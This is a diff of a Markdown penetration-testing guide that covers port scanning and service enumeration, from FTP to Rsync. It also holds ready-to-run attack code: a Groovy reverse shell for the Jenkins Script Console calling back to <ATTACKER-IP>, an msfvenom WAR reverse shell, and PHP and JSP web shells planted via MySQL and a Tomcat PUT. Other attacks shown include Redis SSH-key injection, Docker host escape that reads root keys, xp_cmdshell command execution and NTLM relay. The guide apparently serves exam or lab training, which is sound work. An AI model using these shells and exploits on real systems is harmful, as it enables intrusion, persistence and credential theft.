@@ -15,12 +15,12 @@ difficulty: intermediate
 > [!ABSTRACT] Goal
 > For every live host, identify all open ports, services, versions, and misconfigurations. This phase feeds directly into exploitation — the more thorough, the better.
 
-> [!CAUTION] The Golden Rule of Enumeration
+> [!CAUTION] Rule
 > **⚠️ Complete enumeration of ALL hosts before pivoting to exploitation.** Use `-oN`, `-oX`, or `-oA` to save all scan output for your report.
 
 ---
 
-## 📡 4.1 Port Scanning
+## 4.1 Port Scanning
 
 > [!EXAMPLE] The 4-Step Nmap Methodology
 > ```bash
@@ -35,17 +35,14 @@ difficulty: intermediate
 > 
 > # STEP 4 – Aggressive scan (OS detection + traceroute + scripts) – use carefully
 > sudo nmap -A -p <ports> -oN aggressive.txt <IP>
-> ```
-
-> [!EXAMPLE] Automated Scanning
-> ```bash
+> 
 > # Automated multi-scan tool – runs many nmap scans and web enum automatically
 > autorecon <IP>           # Good for CTF/exam environments
 > ```
 
 ---
 
-## 🛠️ 4.2 Service Enumeration by Port/Protocol
+## 4.2 Service Enumeration by Port/Protocol
 
 ### 📂 FTP – Port 21
 
@@ -85,10 +82,7 @@ difficulty: intermediate
 > 
 > # Toggle passive mode if connection hangs (firewall issue)
 > > passive
-> ```
-
-> [!EXAMPLE] Metasploit & Known CVEs
-> ```bash
+> 
 > # Metasploit FTP auxiliary modules
 > use auxiliary/scanner/ftp/ftp_version     # Detect version + banner
 > use auxiliary/scanner/ftp/anonymous       # Check anonymous login
@@ -104,7 +98,7 @@ difficulty: intermediate
 > # Manual: SITE CPFR /etc/passwd  →  SITE CPTO /var/www/html/passwd.txt
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Config files, SSH keys, database dumps, credentials in plaintext, web app source code, writable directories (for planting web shells), backdoored FTP versions (vsftpd 2.3.4, ProFTPD 1.3.5).
 
 ### 📂 SSH – Port 22
@@ -136,10 +130,7 @@ difficulty: intermediate
 > # Get server host key (useful for MITM detection)
 > ssh-keyscan -t rsa,dsa,ecdsa,ed25519 <IP>
 > ssh-keyscan -p 22 <IP> >> known_hosts
-> ```
-
-> [!EXAMPLE] Cracking Keys & Post-Exploitation
-> ```bash
+> 
 > # Crack a found private key (id_rsa) with john
 > ssh2john id_rsa > id_rsa.hash
 > john id_rsa.hash --wordlist=/usr/share/wordlists/rockyou.txt
@@ -166,7 +157,7 @@ difficulty: intermediate
 > chmod 600 ~/.ssh/authorized_keys
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Weak SSH version (< 7.x), keyboard-interactive auth enabled, private keys exposed via other services, known_hosts revealing internal hosts, weak key passphrases, password auth enabled (allows brute force).
 
 ### 📂 SMTP – Port 25 / 465 / 587
@@ -188,14 +179,6 @@ difficulty: intermediate
 > nmap -p 25 --script smtp-enum-users,smtp-commands,smtp-open-relay <IP>
 > nmap -p 25 --script smtp-ntlm-info --script-args smtp.domain=<domain> <IP>  # Reveals internal domain info
 > 
-> # Metasploit SMTP modules
-> use auxiliary/scanner/smtp/smtp_version
-> use auxiliary/scanner/smtp/smtp_enum
-> set USER_FILE /usr/share/seclists/Usernames/top-usernames-shortlist.txt
-> ```
-
-> [!EXAMPLE] Open Relay Testing & Sending
-> ```bash
 > # swaks – Swiss Army Knife for SMTP (send test emails, test auth)
 > swaks --to test@<domain> --from attacker@evil.com --server <IP>
 > swaks --to test@<domain> --from attacker@evil.com --server <IP> --auth LOGIN --auth-user admin --auth-password pass
@@ -211,17 +194,19 @@ difficulty: intermediate
 > .
 > QUIT
 > 
+> # Metasploit SMTP modules
+> use auxiliary/scanner/smtp/smtp_version
+> use auxiliary/scanner/smtp/smtp_enum
+> set USER_FILE /usr/share/seclists/Usernames/top-usernames-shortlist.txt
+> ```
+> ```python
 > # Python quick relay test
-> python3 -c "
 > import smtplib
 > s = smtplib.SMTP('<IP>', 25)
 > s.sendmail('test@test.com', 'victim@target.com', 'Subject: Test\n\nBody')
 > print('Sent!')
 > s.quit()
-> "
 > ```
-
-> [!EXAMPLE] POP3 / IMAP Enumeration
 > ```bash
 > # Enumerate POP3 / IMAP (if mail is accessible)
 > nc -nv <IP> 110
@@ -229,7 +214,6 @@ difficulty: intermediate
 > > PASS password
 > > LIST              # List emails
 > > RETR 1           # Read email 1
-> 
 > nc -nv <IP> 143
 > > a1 LOGIN admin password
 > > a2 LIST "" "*"   # List folders
@@ -237,7 +221,7 @@ difficulty: intermediate
 > > a4 FETCH 1 BODY[]
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Open relay (can be abused for phishing), user enumeration via VRFY/EXPN/RCPT, STARTTLS not enforced, NTLM info disclosure, credentials in transit, POP3/IMAP accessible without TLS.
 
 ### 📂 DNS – Port 53
@@ -258,16 +242,6 @@ difficulty: intermediate
 > # Reverse DNS lookup
 > dig -x <IP> @<IP>
 > 
-> # host command – quick lookups
-> host -t A <domain>
-> host -t MX <domain>
-> host -t NS <domain>
-> host -t axfr <domain> <nameserver>     # Zone transfer attempt
-> host <IP>                              # Reverse lookup
-> ```
-
-> [!EXAMPLE] Advanced DNS Tools
-> ```bash
 > # amass – comprehensive passive + active subdomain enumeration
 > amass enum -d <domain> -o amass_passive.txt
 > amass enum -active -d <domain> -o amass_active.txt
@@ -285,6 +259,20 @@ difficulty: intermediate
 > cat subdomains.txt | dnsx -resp -o resolved.txt
 > dnsx -d <domain> -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -o dnsx_out.txt
 > 
+> # host command – quick lookups
+> host -t A <domain>
+> host -t MX <domain>
+> host -t NS <domain>
+> host -t axfr <domain> <nameserver>     # Zone transfer attempt
+> host <IP>                              # Reverse lookup
+> 
+> # Check for DNS cache snooping (tells you what sites users have visited)
+> nmap -p 53 --script dns-cache-snoop --script-args dns-cache-snoop.mode=timed <IP>
+> 
+> # Check if recursive queries allowed (DNS amplification risk)
+> nmap -p 53 --script dns-recursion <IP>
+> dig @<IP> google.com                   # If this works, recursion is open
+> 
 > # dnsrecon full scan modes
 > dnsrecon -d <domain> -t std            # Standard enumeration
 > dnsrecon -d <domain> -t rvl           # Reverse lookup of IP range
@@ -292,22 +280,12 @@ difficulty: intermediate
 > dnsrecon -d <domain> -t srv           # SRV record enumeration
 > ```
 
-> [!EXAMPLE] DNS Misconfiguration Checks
-> ```bash
-> # Check for DNS cache snooping (tells you what sites users have visited)
-> nmap -p 53 --script dns-cache-snoop --script-args dns-cache-snoop.mode=timed <IP>
-> 
-> # Check if recursive queries allowed (DNS amplification risk)
-> nmap -p 53 --script dns-recursion <IP>
-> dig @<IP> google.com                   # If this works, recursion is open
-> ```
-
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Zone transfer allowed (critical finding), internal hostnames revealed, wildcard DNS records, recursive queries allowed (amplification), DNS cache snooping, SRV records exposing internal services.
 
 ### 📂 HTTP/HTTPS – Ports 80 / 443 / 8080 / 8443
 
-> [!EXAMPLE] Fingerprinting & Directory Bruteforcing
+> [!EXAMPLE] Fingerprinting, Directory Bruteforcing & Spiders
 > ```bash
 > # Fingerprint the web server and technologies
 > whatweb http://<IP>
@@ -317,6 +295,24 @@ difficulty: intermediate
 > gobuster dir -u http://<IP> -w /usr/share/seclists/Discovery/Web-Content/common.txt -x php,html,txt,bak -o gobuster.txt
 > ffuf -u http://<IP>/FUZZ -w /usr/share/seclists/Discovery/Web-Content/raft-medium-directories.txt -o ffuf.txt
 > feroxbuster -u http://<IP> -w /usr/share/seclists/Discovery/Web-Content/common.txt
+> 
+> # Check for virtual hosts (different sites on same IP)
+> gobuster vhost -u http://<IP> -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
+> 
+> # Nikto – web vulnerability scanner (noisy but comprehensive)
+> nikto -h http://<IP> -o nikto.txt
+> 
+> # Check for sensitive files that are commonly exposed
+> curl http://<IP>/.git/HEAD        # Exposed .git repo
+> curl http://<IP>/.env             # Environment file with credentials
+> curl http://<IP>/backup.zip       # Backup archives
+> curl http://<IP>/phpinfo.php      # PHP configuration dump
+> 
+> # Spider the site for all links and endpoints
+> gospider -s http://<IP> -o gospider_out/
+> hakrawler -url http://<IP> -depth 3
+> 
+> # dirsearch – Python-based directory brute force (good defaults)
 > dirsearch -u http://<IP> -e php,html,js,txt,bak,zip,sql -o dirsearch_out.txt
 > dirsearch -u http://<IP> -w /usr/share/seclists/Discovery/Web-Content/common.txt
 > 
@@ -324,55 +320,17 @@ difficulty: intermediate
 > wfuzz -c -w /usr/share/seclists/Discovery/Web-Content/common.txt --hc 404 http://<IP>/FUZZ
 > wfuzz -c -w /usr/share/seclists/Discovery/Web-Content/raft-medium-files.txt --hc 404,403 http://<IP>/FUZZ
 > 
-> # Check for virtual hosts (different sites on same IP)
-> gobuster vhost -u http://<IP> -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt
-> ```
-
-> [!EXAMPLE] Spiders, Scanners & WAF Detection
-> ```bash
-> # Nikto – web vulnerability scanner (noisy but comprehensive)
-> nikto -h http://<IP> -o nikto.txt
-> 
-> # Spider the site for all links and endpoints
-> gospider -s http://<IP> -o gospider_out/
-> hakrawler -url http://<IP> -depth 3
-> 
 > # eyewitness – screenshot web interfaces (great for large scopes)
 > eyewitness --web -f urls.txt --no-prompt
 > eyewitness --web --single http://<IP>
-> 
+> ```
+
+> [!EXAMPLE] WAFs, Headers, Repos & Configs
+> ```bash
 > # Identify WAF (Web Application Firewall) – changes your attack approach
 > wafw00f http://<IP>
 > nmap -p 80,443 --script http-waf-detect <IP>
-> ```
-
-> [!EXAMPLE] Sensitive Files, Repos & Configs
-> ```bash
-> # Check for sensitive files that are commonly exposed
-> curl http://<IP>/.git/HEAD        # Exposed .git repo
-> curl http://<IP>/.env             # Environment file with credentials
-> curl http://<IP>/backup.zip       # Backup archives
-> curl http://<IP>/phpinfo.php      # PHP configuration dump
 > 
-> # Check for exposed .svn, .hg repositories
-> curl http://<IP>/.svn/entries
-> curl http://<IP>/.hg/store/00manifest.i
-> 
-> # git-dumper – extract source code from exposed .git directory
-> git-dumper http://<IP>/.git ./git_dump
-> cd git_dump && git log --oneline    # Check commit history for credentials
-> git diff HEAD~1                     # See what changed in last commit
-> 
-> # Scan for common backup and config files
-> for f in .env .env.backup .env.local config.php config.bak wp-config.php.bak \
->          database.php settings.php application.properties web.config.bak; do
->   code=$(curl -so /dev/null -w "%{http_code}" http://<IP>/$f)
->   [[ $code != 404 ]] && echo "[!] Found: $f (HTTP $code)"
-> done
-> ```
-
-> [!EXAMPLE] HTTP Methods, Headers & Misc
-> ```bash
 > # Check HTTP methods (PUT = potential file upload, DELETE = destructive)
 > curl -X OPTIONS http://<IP>/ -v
 > nmap -p 80,443 --script http-methods <IP>
@@ -383,6 +341,22 @@ difficulty: intermediate
 > # Check security headers (each missing header = potential finding)
 > curl -sI http://<IP> | grep -iE 'X-Frame-Options|X-XSS-Protection|Content-Security-Policy|Strict-Transport|X-Content-Type|Referrer-Policy'
 > 
+> # git-dumper – extract source code from exposed .git directory
+> git-dumper http://<IP>/.git ./git_dump
+> cd git_dump && git log --oneline    # Check commit history for credentials
+> git diff HEAD~1                     # See what changed in last commit
+> 
+> # Check for exposed .svn, .hg repositories
+> curl http://<IP>/.svn/entries
+> curl http://<IP>/.hg/store/00manifest.i
+> 
+> # Scan for common backup and config files
+> for f in .env .env.backup .env.local config.php config.bak wp-config.php.bak \
+>          database.php settings.php application.properties web.config.bak; do
+>   code=$(curl -so /dev/null -w "%{http_code}" http://<IP>/$f)
+>   [[ $code != 404 ]] && echo "[!] Found: $f (HTTP $code)"
+> done
+> 
 > # Check for HTTP to HTTPS redirect issues and mixed content
 > curl -Lv http://<IP> 2>&1 | grep -i location
 > 
@@ -390,7 +364,7 @@ difficulty: intermediate
 > curl "https://internetdb.shodan.io/<IP>"
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Admin panels, backup files, .git/.svn repositories with source code, login forms, API endpoints, default credentials, version disclosure, WAF presence (affects attack strategy), HTTP TRACE enabled, missing security headers, PUT method enabled (file upload), exposed config/env files.
 
 ### 📂 SMB – Ports 139 / 445
@@ -417,13 +391,9 @@ difficulty: intermediate
 > # Comprehensive SMB enumeration (users, groups, shares, policies)
 > enum4linux-ng -A <IP> | tee enum4linux.txt
 > 
-> # Check for EternalBlue (MS17-010) & MS08-067 vulnerabilities
+> # Check for EternalBlue (MS17-010) vulnerability
 > nmap -p 445 --script smb-vuln-ms17-010 <IP>
-> nmap -p 445 --script smb-vuln-ms08-067 <IP>
-> ```
-
-> [!EXAMPLE] rpcclient & SID Enumeration
-> ```bash
+> 
 > # rpcclient – enumerate users and domain info (null session)
 > rpcclient -U "" -N <IP>
 > > srvinfo           # Server info
@@ -436,13 +406,6 @@ difficulty: intermediate
 > > getdompwinfo      # Password policy (length, complexity, lockout)
 > > enumprinters      # Enumerate printers (often overlooked)
 > 
-> # SID enumeration via lookupsid
-> impacket-lookupsid <domain>/<user>:<pass>@<IP>     # Brute force user RIDs
-> impacket-lookupsid anonymous@<IP>                   # No creds (null session)
-> ```
-
-> [!EXAMPLE] NetExec (CrackMapExec) & SMBMap
-> ```bash
 > # netexec (formerly crackmapexec) – Swiss Army Knife for SMB
 > netexec smb <IP> -u '' -p ''                       # Null session test
 > netexec smb <IP> -u 'guest' -p ''                  # Guest account test
@@ -459,9 +422,6 @@ difficulty: intermediate
 > # Spider/search shares for interesting files
 > netexec smb <IP> -u <user> -p <pass> -M spider_plus -o READ_ONLY=true
 > 
-> # Check SMB signing (disabled = NTLM relay attacks possible)
-> netexec smb 192.168.1.0/24 --gen-relay-list relay_targets.txt
-> 
 > # smbmap – recursive listing and access check
 > smbmap -H <IP> -u <user> -p <pass> -R             # Recursive share listing
 > smbmap -H <IP> -u <user> -p <pass> -r <share>     # List specific share contents
@@ -469,23 +429,31 @@ difficulty: intermediate
 > smbmap -H <IP> -u <user> -p <pass> --upload '/local/shell.php' '<share>\shell.php'
 > ```
 
-> [!EXAMPLE] GPP (Group Policy Preferences) Passwords
+> [!EXAMPLE] GPP, Legacy Vulns & SID Enumeration
 > ```bash
-> # Check for GPP passwords – cpassword field
+> # Check for GPP (Group Policy Preferences) passwords – cpassword field
 > # Found in: \\<DC>\SYSVOL\<domain>\Policies\...\Groups.xml
 > smbclient //<IP>/SYSVOL -U <user>%<pass>
 > > recurse ON
 > > prompt OFF
 > > mget *             # Download all SYSVOL files
-> 
 > # Search for cpassword:
 > grep -ri "cpassword" ./sysvol_dump/
-> 
 > # Decrypt found cpassword:
 > gpp-decrypt <cpassword_value>
+> 
+> # Check for MS08-067 (legacy – still found in old networks)
+> nmap -p 445 --script smb-vuln-ms08-067 <IP>
+> 
+> # SID enumeration via lookupsid
+> impacket-lookupsid <domain>/<user>:<pass>@<IP>     # Brute force user RIDs
+> impacket-lookupsid anonymous@<IP>                   # No creds (null session)
+> 
+> # Check SMB signing (disabled = NTLM relay attacks possible)
+> netexec smb 192.168.1.0/24 --gen-relay-list relay_targets.txt
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Null/guest session access, writable shares (file planting), sensitive files (configs, backups, scripts), EternalBlue MS17-010, MS08-067, SMB signing disabled (enables relay), GPP cpassword, SYSVOL readable.
 
 ### 📂 LDAP – Ports 389 / 636 / 3268 / 3269
@@ -521,7 +489,7 @@ difficulty: intermediate
 > netexec ldap <IP> -u <user> -p <pass> -M adcs                  # AD Certificate Services
 > ```
 
-> [!EXAMPLE] Advanced LDAP Queries
+> [!EXAMPLE] Advanced LDAP Queries & Relay
 > ```bash
 > # CRITICAL: Search for passwords stored in description fields (very common!)
 > ldapsearch -x -H ldap://<IP> -D "<user>@<domain>" -w <pass> \
@@ -545,7 +513,7 @@ difficulty: intermediate
 > ntlmrelayx.py -t ldap://<DC-IP> --escalate-user <low-priv-user>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Anonymous bind allowed, user account descriptions containing passwords (extremely common!), accounts without pre-auth (AS-REP roastable), unconstrained delegation, LAPS passwords readable, LDAP signing not enforced (relay attack).
 
 ### 📂 Kerberos – Port 88
@@ -562,7 +530,7 @@ difficulty: intermediate
 > nmap -p 88 --script krb5-enum-users --script-args krb5-enum-users.realm='<DOMAIN>' <IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Valid usernames (for further attacks), accounts without pre-auth required (AS-REP roastable).
 
 ### 📂 RPC – Ports 111 / 135
@@ -576,13 +544,13 @@ difficulty: intermediate
 > rpcclient -U "" -N <IP>
 > 
 > # Inside rpcclient shell
-> # srvinfo           # OS and server info
-> # enumdomusers      # List users with RIDs
-> # enumdomgroups     # List groups
-> # querygroup 0x200  # Query specific group
-> # querydominfo      # Domain info
-> # netshareenum      # Shares
-> # getdompwinfo      # Password policy
+> srvinfo           # OS and server info
+> enumdomusers      # List users with RIDs
+> enumdomgroups     # List groups
+> querygroup 0x200  # Query specific group
+> querydominfo      # Domain info
+> netshareenum      # Shares
+> getdompwinfo      # Password policy
 > ```
 
 ### 📂 SNMP – Port 161 (UDP)
@@ -608,7 +576,7 @@ difficulty: intermediate
 > nmap -sU -p 161 --script snmp-brute,snmp-info,snmp-sysdescr <IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Community strings, usernames, running processes, network interfaces, installed software.
 
 ### 📂 NFS – Ports 111 / 2049
@@ -630,8 +598,8 @@ difficulty: intermediate
 > cat /etc/exports     # On target if accessible
 > ```
 
-> [!CHECK] 🎯 What to look for
-> World-readable exports, `no_root_squash` misconfig, SSH keys, sensitive files, ability to write files.
+> [!CHECK] Things to look for
+> World-readable exports, no_root_squash misconfig, SSH keys, sensitive files, ability to write files.
 
 ### 📂 MSSQL – Port 1433
 
@@ -644,19 +612,20 @@ difficulty: intermediate
 > mssqlclient.py <DOMAIN>/<user>:<pass>@<IP> -windows-auth
 > mssqlclient.py <user>:<pass>@<IP>
 > 
-> # Inside mssqlclient shell
-> # SQL> SELECT @@version;          # MSSQL version
-> # SQL> SELECT name FROM master..sysdatabases;   # List DBs
-> # SQL> USE <db>; SELECT name FROM sysobjects WHERE xtype='U';  # Tables
-> # SQL> EXEC xp_cmdshell 'whoami'; # RCE if enabled
-> # SQL> EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; # Enable xp_cmdshell
-> 
 > # Brute force
 > nmap -p 1433 --script ms-sql-brute --script-args userdb=users.txt,passdb=pass.txt <IP>
 > ```
+> ```sql
+> -- Inside mssqlclient shell
+> SELECT @@version;          -- MSSQL version
+> SELECT name FROM master..sysdatabases;   -- List DBs
+> USE <db>; SELECT name FROM sysobjects WHERE xtype='U';  -- Tables
+> EXEC xp_cmdshell 'whoami'; -- RCE if enabled
+> EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE; -- Enable xp_cmdshell
+> ```
 
-> [!CHECK] 🎯 What to look for
-> Empty SA password, `xp_cmdshell` enabled (= RCE), linked servers, cleartext credentials in DB.
+> [!CHECK] Things to look for
+> Empty SA password, xp_cmdshell enabled (= RCE), linked servers, cleartext credentials in DB.
 
 ### 📂 MySQL – Port 3306
 
@@ -680,7 +649,7 @@ difficulty: intermediate
 > SELECT '<?php system($_GET["cmd"]); ?>' INTO OUTFILE '/var/www/html/shell.php';  -- Write shell
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Blank root password, FILE privilege (file read/write), credentials in application databases.
 
 ### 📂 PostgreSQL – Port 5432
@@ -725,7 +694,7 @@ difficulty: intermediate
 > nmap -p 3389 --script rdp-vuln-ms12-020 <IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > BlueKeep/DejaBlue vulnerabilities, NLA disabled, weak credentials.
 
 ### 📂 WinRM – Ports 5985 / 5986
@@ -742,9 +711,9 @@ difficulty: intermediate
 > evil-winrm -i <IP> -u <user> -p <pass> -s /path/to/scripts/    # Load PS scripts
 > 
 > # Inside evil-winrm
-> # > upload <local_file>
-> # > download <remote_file>
-> # > Invoke-BloodHound -CollectionMethod All   # If BloodHound PS loaded
+> > upload <local_file>
+> > download <remote_file>
+> > Invoke-BloodHound -CollectionMethod All   # If BloodHound PS loaded
 > ```
 
 ### 📂 TFTP – Port 69 (UDP)
@@ -754,8 +723,8 @@ difficulty: intermediate
 > # TFTP (Trivial FTP – no auth) – commonly exposes configs on network devices
 > nmap -sU -p 69 --script tftp-enum <IP>
 > tftp <IP>
-> # > get <filename>
-> # > put <filename>
+> > get <filename>
+> > put <filename>
 > ```
 
 ### 📂 VoIP / SIP – Port 5060
@@ -778,17 +747,6 @@ difficulty: intermediate
 > redis-cli -h <IP>
 > redis-cli -h <IP> ping                      # Should return PONG if accessible
 > 
-> # Authenticated Redis (if password required)
-> redis-cli -h <IP> -a <password>
-> redis-cli -h <IP> AUTH <password>
-> 
-> # Nmap
-> nmap -p 6379 --script redis-info <IP>
-> 
-> # Brute force Redis password
-> hydra -P /usr/share/wordlists/rockyou.txt redis://<IP>
-> ```
-> ```bash
 > # Basic enumeration (inside redis-cli)
 > INFO                                         # Server info, version, OS
 > INFO server
@@ -806,10 +764,7 @@ difficulty: intermediate
 > LRANGE <key> 0 -1            # List all values in a list
 > HGETALL <key>                # All fields in a hash
 > SMEMBERS <key>               # All members of a set
-> ```
-
-> [!EXAMPLE] Redis RCE Vectors
-> ```bash
+> 
 > # Redis RCE via SSH key injection (if server runs as root)
 > # 1. Generate SSH key pair
 > ssh-keygen -t rsa -f redis_key -N ""
@@ -832,10 +787,20 @@ difficulty: intermediate
 > redis-cli -h <IP> CONFIG SET dir /var/www/html
 > redis-cli -h <IP> CONFIG SET dbfilename shell.php
 > redis-cli -h <IP> BGSAVE
+> 
+> # Authenticated Redis (if password required)
+> redis-cli -h <IP> -a <password>
+> redis-cli -h <IP> AUTH <password>
+> 
+> # Nmap
+> nmap -p 6379 --script redis-info <IP>
+> 
+> # Brute force Redis password
+> hydra -P /usr/share/wordlists/rockyou.txt redis://<IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
-> Unauthenticated access, `CONFIG SET` writable, SSH key injection path, cron/webshell RCE paths, sensitive data in keys (sessions, tokens, credentials).
+> [!CHECK] Things to look for
+> Unauthenticated access, CONFIG SET writable, SSH key injection path, cron/webshell RCE paths, sensitive data in keys (sessions, tokens, credentials).
 
 ### 📂 MongoDB – Port 27017 / 27018
 
@@ -850,6 +815,9 @@ difficulty: intermediate
 > 
 > # Authenticated connection
 > mongosh --host <IP> -u <user> -p <pass> --authenticationDatabase admin
+> 
+> # Check version for known CVEs
+> # db.version()
 > ```
 > ```javascript
 > // Inside MongoDB shell
@@ -857,26 +825,23 @@ difficulty: intermediate
 > use <database>                            // Switch to database
 > show collections                          // List tables/collections
 > db.<collection>.find()                    // Dump all documents
-> db.<collection>.find().limit(5)           // Limit output
-> db.<collection>.count()                   // Count documents
+> db.<collection>.find().limit(5)          // Limit output
+> db.<collection>.count()                  // Count documents
 > db.getUsers()                             // List users (admin DB)
 > db.adminCommand({listDatabases:1})
 > 
 > // Common databases to check
 > use admin
-> db.system.users.find()                    // All users with password hashes
+> db.system.users.find()                   // All users with password hashes
 > use config
 > use local
 > 
 > // Search for credentials
 > db.<collection>.find({}, {password:1, username:1, email:1})
 > db.<collection>.find({$where: "this.password != ''"})
-> 
-> // Check version for known CVEs
-> db.version()
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > No authentication required (critical), admin database accessible, user credentials exposed, sensitive application data.
 
 ### 📂 Elasticsearch – Ports 9200 / 9300
@@ -908,7 +873,7 @@ difficulty: intermediate
 > nmap -p 9200 --script http-elasticsearch-info <IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > No authentication (default), PII/credentials in indices, internal infrastructure info in cluster settings, version exposing CVEs (e.g., CVE-2014-3120 RCE).
 
 ### 📂 Apache Tomcat – Ports 8080 / 8443 / 8009
@@ -931,16 +896,6 @@ difficulty: intermediate
 > set RHOSTS <IP>
 > set RPORT 8080
 > 
-> # Apache JServ Protocol (AJP) – Port 8009 – Ghostcat CVE-2020-1938
-> nmap -p 8009 --script ajp-headers <IP>
-> use auxiliary/admin/http/tomcat_ghostcat    # Read arbitrary files
-> 
-> # Check for CVE-2017-12617 (JSP upload via PUT)
-> curl -X PUT "http://<IP>:8080/shell.jsp/" -d "<%Runtime.getRuntime().exec(request.getParameter(\"cmd\"));%>"
-> ```
-
-> [!EXAMPLE] Tomcat WAR Deployment (RCE)
-> ```bash
 > # If manager access gained → deploy WAR reverse shell
 > # Generate WAR payload
 > msfvenom -p java/shell_reverse_tcp LHOST=<ATTACKER-IP> LPORT=4444 -f war -o shell.war
@@ -954,10 +909,17 @@ difficulty: intermediate
 > use exploit/multi/http/tomcat_mgr_upload
 > set HttpUsername admin
 > set HttpPassword admin
+> 
+> # Apache JServ Protocol (AJP) – Port 8009 – Ghostcat CVE-2020-1938
+> nmap -p 8009 --script ajp-headers <IP>
+> use auxiliary/admin/http/tomcat_ghostcat    # Read arbitrary files
+> 
+> # Check for CVE-2017-12617 (JSP upload via PUT)
+> curl -X PUT "http://<IP>:8080/shell.jsp/" -d "<%Runtime.getRuntime().exec(request.getParameter(\"cmd\"));%>"
 > ```
 
-> [!CHECK] 🎯 What to look for
-> Default credentials on `/manager`, Ghostcat AJP (CVE-2020-1938), PUT method enabled (CVE-2017-12617), old Tomcat versions with known RCE.
+> [!CHECK] Things to look for
+> Default credentials on /manager, Ghostcat AJP (CVE-2020-1938), PUT method enabled (CVE-2017-12617), old Tomcat versions with known RCE.
 
 ### 📂 Jenkins – Port 8080 / 50000
 
@@ -987,13 +949,10 @@ difficulty: intermediate
 > # Check Jenkins CLI for unauthenticated access
 > java -jar jenkins-cli.jar -s http://<IP>:8080 help 2>&1
 > ```
-
-> [!EXAMPLE] Groovy Script Console RCE
 > ```groovy
 > // If admin access gained → RCE via Script Console (Groovy)
 > // Navigate to: Manage Jenkins → Script Console
-> 
-> // Linux Groovy reverse shell:
+> // Groovy reverse shell:
 > String host="<ATTACKER-IP>"; int port=4444;
 > String cmd="/bin/bash"; Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();
 > Socket s=new Socket(host,port); InputStream pi=p.getInputStream(),pe=p.getErrorStream(),si=s.getInputStream();
@@ -1007,7 +966,7 @@ difficulty: intermediate
 > println proc.text
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Unauthenticated API access, default/weak credentials, Script Console accessible (= instant RCE via Groovy), stored credentials in Jenkins credential store, JNLP agent port 50000 accessible.
 
 ### 📂 Oracle Database – Port 1521
@@ -1040,12 +999,12 @@ difficulty: intermediate
 > -- Inside sqlplus
 > SELECT * FROM v$version;                   -- Database version
 > SELECT * FROM dba_users;                   -- All users
-> SELECT name FROM v$database;               -- Database name
-> SELECT username,password FROM dba_users;   -- Hashed passwords
-> EXEC xp_cmdshell('whoami');                -- RCE if Java enabled
+> SELECT name FROM v$database;              -- Database name
+> SELECT username,password FROM dba_users;  -- Hashed passwords
+> EXEC xp_cmdshell('whoami');               -- RCE if Java enabled
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Default credentials (system/oracle, scott/tiger), SID enumeration, Java stored procedures enabling OS command execution, world-readable audit logs.
 
 ### 📂 IPMI – Port 623 (UDP)
@@ -1076,7 +1035,7 @@ difficulty: intermediate
 > ipmitool -I lanplus -H <IP> -U admin -P <pass> sol activate    # Serial-over-LAN console
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Cipher zero authentication bypass (critical), RAKP hash dumping (allows offline cracking), default credentials (admin:admin, ADMIN:ADMIN, root:calvin for Dell iDRAC).
 
 ### 📂 Docker API – Port 2375 / 2376
@@ -1093,12 +1052,6 @@ difficulty: intermediate
 > docker -H tcp://<IP>:2375 ps -a
 > docker -H tcp://<IP>:2375 images
 > 
-> # Nmap
-> nmap -p 2375,2376 --script docker-version <IP>
-> ```
-
-> [!EXAMPLE] Docker Host Escape & Persistence
-> ```bash
 > # Escape to host filesystem via container with volume mount
 > docker -H tcp://<IP>:2375 run -v /:/mnt --rm -it alpine chroot /mnt sh
 > # Now you have root access to the host filesystem!
@@ -1109,9 +1062,12 @@ difficulty: intermediate
 > 
 > # Read host SSH keys
 > docker -H tcp://<IP>:2375 run -v /:/mnt --rm alpine cat /mnt/root/.ssh/id_rsa
+> 
+> # Nmap
+> nmap -p 2375,2376 --script docker-version <IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > Unauthenticated API (= instant root via volume mount), TLS not configured on port 2376, sensitive data in container env vars/images.
 
 ### 📂 Memcached – Port 11211
@@ -1122,10 +1078,6 @@ difficulty: intermediate
 > nc -nv <IP> 11211
 > telnet <IP> 11211
 > 
-> # Nmap
-> nmap -p 11211 --script memcached-info <IP>
-> ```
-> ```text
 > # Inside memcached session
 > stats                    # Server statistics and version
 > stats items              # Slab class statistics
@@ -1138,9 +1090,12 @@ difficulty: intermediate
 > 
 > # Get value of specific key
 > get <key>
+> 
+> # Nmap
+> nmap -p 11211 --script memcached-info <IP>
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
 > No authentication (standard - but still check for sensitive cached data), session tokens, plaintext credentials, PII in cache.
 
 ### 📂 Rsync – Port 873
@@ -1168,7 +1123,7 @@ difficulty: intermediate
 > rsync -av --password-file=pass.txt rsync://<user>@<IP>/<module>/ ./
 > ```
 
-> [!CHECK] 🎯 What to look for
+> [!CHECK] Things to look for
